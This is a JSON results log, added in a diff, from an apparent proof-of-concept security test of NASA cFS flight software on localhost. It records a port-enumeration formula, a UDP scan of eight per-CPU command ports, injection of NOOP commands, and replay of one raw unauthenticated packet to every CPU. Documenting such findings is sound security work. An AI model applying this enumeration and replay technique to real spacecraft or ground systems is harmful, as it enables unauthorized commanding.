@@ -1,0 +1,205 @@
+{
+  "poc_id": "POC-22",
+  "finding_id": "CS-05",
+  "name": "cFS Multi-CPU Port Enumeration + No SP_AUTH",
+  "mitre": [
+    "T1046",
+    "T1595.001",
+    "T1210"
+  ],
+  "sparta": [
+    "REC-0003",
+    "REC-0006",
+    "IMP-0002"
+  ],
+  "started": "2026-04-26T20:12:24.958366",
+  "predicted_ports": [
+    {
+      "cpu_id": 1,
+      "port": 1234
+    },
+    {
+      "cpu_id": 2,
+      "port": 1235
+    },
+    {
+      "cpu_id": 3,
+      "port": 1236
+    },
+    {
+      "cpu_id": 4,
+      "port": 1237
+    },
+    {
+      "cpu_id": 5,
+      "port": 1238
+    },
+    {
+      "cpu_id": 6,
+      "port": 1239
+    },
+    {
+      "cpu_id": 7,
+      "port": 1240
+    },
+    {
+      "cpu_id": 8,
+      "port": 1241
+    }
+  ],
+  "live_ports": [
+    {
+      "cpu_id": 1,
+      "port": 1234,
+      "detail": "no_response_timeout"
+    },
+    {
+      "cpu_id": 2,
+      "port": 1235,
+      "detail": "no_response_timeout"
+    },
+    {
+      "cpu_id": 3,
+      "port": 1236,
+      "detail": "no_response_timeout"
+    },
+    {
+      "cpu_id": 4,
+      "port": 1237,
+      "detail": "no_response_timeout"
+    },
+    {
+      "cpu_id": 5,
+      "port": 1238,
+      "detail": "no_response_timeout"
+    },
+    {
+      "cpu_id": 6,
+      "port": 1239,
+      "detail": "no_response_timeout"
+    },
+    {
+      "cpu_id": 7,
+      "port": 1240,
+      "detail": "no_response_timeout"
+    },
+    {
+      "cpu_id": 8,
+      "port": 1241,
+      "detail": "no_response_timeout"
+    }
+  ],
+  "injection_results": [
+    {
+      "cpu_id": 1,
+      "port": 1234,
+      "sent": true
+    },
+    {
+      "cpu_id": 2,
+      "port": 1235,
+      "sent": true
+    },
+    {
+      "cpu_id": 3,
+      "port": 1236,
+      "sent": true
+    },
+    {
+      "cpu_id": 4,
+      "port": 1237,
+      "sent": true
+    },
+    {
+      "cpu_id": 5,
+      "port": 1238,
+      "sent": true
+    },
+    {
+      "cpu_id": 6,
+      "port": 1239,
+      "sent": true
+    },
+    {
+      "cpu_id": 7,
+      "port": 1240,
+      "sent": true
+    },
+    {
+      "cpu_id": 8,
+      "port": 1241,
+      "sent": true
+    }
+  ],
+  "sp_auth_absent_cpus_hit": 8,
+  "sb_no_acl_demo": true,
+  "success": true,
+  "log": [
+    "[2026-04-26 20:12:24.958] POC-22 (CS-05) — cFS Multi-CPU Port Scan + No SP_AUTH",
+    "[2026-04-26 20:12:24.958] Host: 127.0.0.1  Base: 1234  MaxCPUs: 8",
+    "[2026-04-26 20:12:24.958] ============================================================",
+    "[2026-04-26 20:12:24.958] PHASE A — Multi-CPU port formula analysis",
+    "[2026-04-26 20:12:24.958] ============================================================",
+    "[2026-04-26 20:12:24.958] [*] Formula: port = 1234 + ProcessorId - 1",
+    "[2026-04-26 20:12:24.958] [*] Source: ci_lab_app.c:158",
+    "[2026-04-26 20:12:24.958] [*] DEFAULT_CI_LAB_MISSION_BASE_UDP_PORT = 1234",
+    "[2026-04-26 20:12:24.958] [*] No per-CPU authentication — same CI_LAB code on all",
+    "[2026-04-26 20:12:24.958] [*] CCSDS APID does not encode destination ProcessorId",
+    "[2026-04-26 20:12:24.958] [*] SP_AUTH absent — no per-command HMAC",
+    "[2026-04-26 20:12:24.958]   ProcessorId=1  → UDP 1234",
+    "[2026-04-26 20:12:24.958]   ProcessorId=2  → UDP 1235",
+    "[2026-04-26 20:12:24.958]   ProcessorId=3  → UDP 1236",
+    "[2026-04-26 20:12:24.958]   ProcessorId=4  → UDP 1237",
+    "[2026-04-26 20:12:24.958]   ProcessorId=5  → UDP 1238",
+    "[2026-04-26 20:12:24.958]   ProcessorId=6  → UDP 1239",
+    "[2026-04-26 20:12:24.958]   ProcessorId=7  → UDP 1240",
+    "[2026-04-26 20:12:24.958]   ProcessorId=8  → UDP 1241",
+    "[2026-04-26 20:12:24.958] \n============================================================",
+    "[2026-04-26 20:12:24.958] PHASE B — UDP probe: scanning 1234 to 1241",
+    "[2026-04-26 20:12:24.958] ============================================================",
+    "[2026-04-26 20:12:25.459]   [LIVE  ] CPU1 UDP 1234: no_response_timeout",
+    "[2026-04-26 20:12:26.062]   [LIVE  ] CPU2 UDP 1235: no_response_timeout",
+    "[2026-04-26 20:12:26.664]   [LIVE  ] CPU3 UDP 1236: no_response_timeout",
+    "[2026-04-26 20:12:27.266]   [LIVE  ] CPU4 UDP 1237: no_response_timeout",
+    "[2026-04-26 20:12:27.870]   [LIVE  ] CPU5 UDP 1238: no_response_timeout",
+    "[2026-04-26 20:12:28.474]   [LIVE  ] CPU6 UDP 1239: no_response_timeout",
+    "[2026-04-26 20:12:29.078]   [LIVE  ] CPU7 UDP 1240: no_response_timeout",
+    "[2026-04-26 20:12:29.682]   [LIVE  ] CPU8 UDP 1241: no_response_timeout",
+    "[2026-04-26 20:12:29.783] \n[+] Live ports found: 8",
+    "[2026-04-26 20:12:29.783] \n============================================================",
+    "[2026-04-26 20:12:29.783] PHASE C — Inject CI_LAB NOOP + CFE_ES NOOP to each live CPU",
+    "[2026-04-26 20:12:29.783] ============================================================",
+    "[2026-04-26 20:12:29.783] [*] No HMAC required — any host can command any CPU",
+    "[2026-04-26 20:12:29.783]   [+] CPU1 UDP 1234: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:29.833]   [+] CPU2 UDP 1235: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:29.884]   [+] CPU3 UDP 1236: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:29.935]   [+] CPU4 UDP 1237: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:29.986]   [+] CPU5 UDP 1238: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:30.037]   [+] CPU6 UDP 1239: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:30.089]   [+] CPU7 UDP 1240: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:30.140]   [+] CPU8 UDP 1241: CI_LAB NOOP + CFE_ES NOOP injected",
+    "[2026-04-26 20:12:30.191] \n============================================================",
+    "[2026-04-26 20:12:30.191] PHASE D — SP_AUTH absent: same unauthenticated packet accepted by all CPUs",
+    "[2026-04-26 20:12:30.191] ============================================================",
+    "[2026-04-26 20:12:30.191] [*] SP_AUTH would require HMAC-SHA256 on each command",
+    "[2026-04-26 20:12:30.191] [*] Without it: one captured packet can be replayed to ANY CPU",
+    "[2026-04-26 20:12:30.191] [*] Single reference packet: 1884c00100010000",
+    "[2026-04-26 20:12:30.191]   [+] Sent to CPU1 UDP 1234 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.242]   [+] Sent to CPU2 UDP 1235 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.293]   [+] Sent to CPU3 UDP 1236 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.344]   [+] Sent to CPU4 UDP 1237 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.395]   [+] Sent to CPU5 UDP 1238 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.446]   [+] Sent to CPU6 UDP 1239 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.498]   [+] Sent to CPU7 UDP 1240 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.549]   [+] Sent to CPU8 UDP 1241 (IDENTICAL packet, no HMAC)",
+    "[2026-04-26 20:12:30.600] [!] 8 CPUs accepted identical unauthenticated packet",
+    "[2026-04-26 20:12:30.600] \n============================================================",
+    "[2026-04-26 20:12:30.600] PHASE E — SB no-ACL: inject TO_LAB command via CPU-1's CI_LAB port",
+    "[2026-04-26 20:12:30.600] ============================================================",
+    "[2026-04-26 20:12:30.600] [*] SB open subscription model: any App can subscribe/publish any MsgID",
+    "[2026-04-26 20:12:30.600] [*] There is no per-App capability table",
+    "[2026-04-26 20:12:30.600] [*] Injecting TO_LAB_CMD_MID via CI_LAB_PORT demonstrates cross-App routing",
+    "[2026-04-26 20:12:30.600]   [+] TO_LAB NOOP (0x1880) injected via CI_LAB port 1234",
+    "[2026-04-26 20:12:30.600]   [*] SB will route this to TO_LAB — confirms no per-App ACL"
+  ]
+}
